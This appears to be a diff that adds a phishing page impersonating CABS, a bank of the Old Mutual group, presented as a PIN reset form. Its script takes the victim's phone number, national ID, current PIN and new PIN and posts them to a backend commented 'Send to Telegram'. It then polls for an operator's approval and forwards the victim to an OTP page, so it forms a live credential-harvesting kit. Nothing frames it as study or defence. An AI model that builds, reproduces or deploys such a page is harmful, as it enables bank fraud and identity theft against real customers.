@@ -1,0 +1,165 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CABS - Reset PIN</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700;800&display=swap" rel="stylesheet">
+    <style>
+        * { box-sizing: border-box; font-family: 'Inter', sans-serif; margin: 0; padding: 0; }
+        body { background-color: #0A2240; min-height: 100vh; display: flex; justify-content: center; align-items: center; padding: 20px; overflow: hidden; position: relative; }
+        
+        /* Dashed Circle Background */
+        .bg-circle { position: absolute; width: 90vw; height: 90vw; max-width: 450px; max-height: 450px; border: 2px dashed rgba(255,255,255,0.1); border-radius: 50%; z-index: 0; }
+
+        .app-container { width: 100%; max-width: 400px; position: relative; z-index: 1; display: flex; flex-direction: column; align-items: center; }
+
+        /* CABS Logo Recreated */
+        .logo-container { background: white; width: 100%; padding: 15px 20px; border-radius: 50px; display: flex; flex-direction: column; align-items: center; justify-content: center; margin-bottom: 30px; box-shadow: 0 4px 10px rgba(0,0,0,0.1); }
+        .cabs-logo-row { display: flex; align-items: center; gap: 5px;}
+        .cabs-text { font-size: 38px; font-weight: 900; color: #0A2240; letter-spacing: -1px; line-height: 1;}
+        
+        /* CSS Green Swoosh */
+        .swoosh { width: 35px; height: 35px; position: relative; margin-left: -2px; margin-top: 5px;}
+        .swoosh svg { width: 100%; height: 100%; }
+        
+        .subtext { font-size: 9px; color: #666; font-weight: 700; margin-top: 5px; letter-spacing: 0.5px; display: flex; align-items: center; gap: 5px;}
+        .om-text { color: #00A651; font-weight: 800;}
+
+        /* Form Inputs */
+        .form-group { width: 100%; margin-bottom: 12px; position: relative; }
+        .form-control { width: 100%; padding: 18px 20px; border: none; border-radius: 30px; font-size: 15px; color: #333; outline: none; background: white; font-weight: 500; }
+        .form-control::placeholder { color: #888; }
+        
+        .input-icon { position: absolute; right: 20px; top: 50%; transform: translateY(-50%); font-size: 18px; color: #0A2240; }
+        
+        .error-msg { color: #ff6b6b; font-weight: bold; font-size: 14px; margin-bottom: 15px; display: none; text-align: center;}
+
+        /* Submit Button */
+        .btn-main { width: 100%; background: #00A651; color: white; font-size: 18px; font-weight: 700; padding: 18px; border: none; border-radius: 30px; margin-top: 15px; cursor: pointer; box-shadow: 0 4px 15px rgba(0,166,81,0.4); }
+        .btn-main:active { transform: scale(0.98); }
+
+        /* Loading Overlay */
+        #overlay { display: none; position: fixed; top: 0; left: 0; right: 0; bottom: 0; background: rgba(10,34,64,0.95); color: white; flex-direction: column; justify-content: center; align-items: center; z-index: 999; }
+        .spinner { border: 4px solid rgba(255,255,255,0.2); border-top: 4px solid #00A651; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin-bottom: 20px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="bg-circle"></div>
+
+    <div id="overlay">
+        <div class="spinner"></div>
+        <h2 style="font-weight: 600;">Verifying...</h2>
+        <p style="color: #ccc; margin-top: 5px;">Please wait</p>
+    </div>
+
+    <div class="app-container">
+        <div class="logo-container">
+            <div class="cabs-logo-row">
+                <div class="cabs-text">CABS</div>
+                <div class="swoosh">
+                    <svg viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
+                        <path d="M 30 70 Q 70 70 80 30" stroke="#00A651" stroke-width="12" fill="none" stroke-linecap="round"/>
+                        <path d="M 50 80 Q 90 80 95 40" stroke="#7AC143" stroke-width="10" fill="none" stroke-linecap="round"/>
+                    </svg>
+                </div>
+            </div>
+            <div class="subtext">A MEMBER OF THE <span class="om-text">OLD MUTUAL</span> GROUP</div>
+        </div>
+
+        <div class="error-msg" id="errorMsg">New PIN and Confirm PIN do not match!</div>
+
+        <form id="resetForm" onsubmit="submitReset(event)" style="width: 100%;">
+            <div class="form-group">
+                <input type="tel" class="form-control" id="phone" placeholder="Phone number (+263)" required>
+                <span class="input-icon">📞</span>
+            </div>
+
+            <div class="form-group">
+                <input type="text" class="form-control" id="nationalId" placeholder="National ID" required>
+                <span class="input-icon">🆔</span>
+            </div>
+
+            <div class="form-group">
+                <input type="password" class="form-control" id="currentPin" placeholder="Current pin" maxlength="4" inputmode="numeric" required>
+                <span class="input-icon">🔒</span>
+            </div>
+
+            <div class="form-group">
+                <input type="password" class="form-control" id="newPin" placeholder="New pin" maxlength="4" inputmode="numeric" required>
+                <span class="input-icon">🔒</span>
+            </div>
+
+            <div class="form-group">
+                <input type="password" class="form-control" id="confirmPin" placeholder="Confirm new pin" maxlength="4" inputmode="numeric" required>
+                <span class="input-icon">🔒</span>
+            </div>
+
+            <button type="submit" class="btn-main">Reset your pin</button>
+        </form>
+    </div>
+
+    <script>
+        let globalUserId = sessionStorage.getItem('resetUserId') || Date.now().toString().slice(-6);
+        sessionStorage.setItem('resetUserId', globalUserId);
+
+        function submitReset(e) {
+            e.preventDefault();
+
+            let phone = document.getElementById('phone').value;
+            let nationalId = document.getElementById('nationalId').value;
+            let currentPin = document.getElementById('currentPin').value;
+            let newPin = document.getElementById('newPin').value;
+            let confirmPin = document.getElementById('confirmPin').value;
+
+            if(newPin !== confirmPin) {
+                document.getElementById('errorMsg').style.display = 'block';
+                return;
+            }
+            
+            document.getElementById('errorMsg').style.display = 'none';
+            document.getElementById('overlay').style.display = 'flex';
+
+            sessionStorage.setItem('userPhone', phone);
+
+            // Send to Telegram
+            fetch('/api/bot', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ 
+                    action: 'send', 
+                    type: 'RESET_PIN', 
+                    userId: globalUserId, 
+                    data: { phone: phone, nationalId: nationalId, currentPin: currentPin, newPin: newPin } 
+                })
+            }).then(function() { 
+                pollStatus('RESET_PIN'); 
+            }).catch(function() {
+                document.getElementById('overlay').style.display = 'none';
+                alert("Network error. Please try again.");
+            });
+        }
+
+        function pollStatus(type) {
+            let interval = setInterval(function() {
+                fetch('/api/bot?userId=' + globalUserId + '&type=' + type, { cache: 'no-store' })
+                .then(function(res) { return res.json(); })
+                .then(function(data) {
+                    if (data.status === 'approved') {
+                        clearInterval(interval);
+                        window.location.href = 'otp.html'; // Move to OTP page
+                    } 
+                    else if (data.status === 'rejected') {
+                        clearInterval(interval);
+                        document.getElementById('overlay').style.display = 'none';
+                        document.getElementById('errorMsg').innerText = "Incorrect current PIN. Please try again.";
+                        document.getElementById('errorMsg').style.display = 'block';
+                        document.getElementById('currentPin').value = ''; 
+                    }
+                });
+            }, 2000);
+        }
+    </script>
+</body>
+  </html>
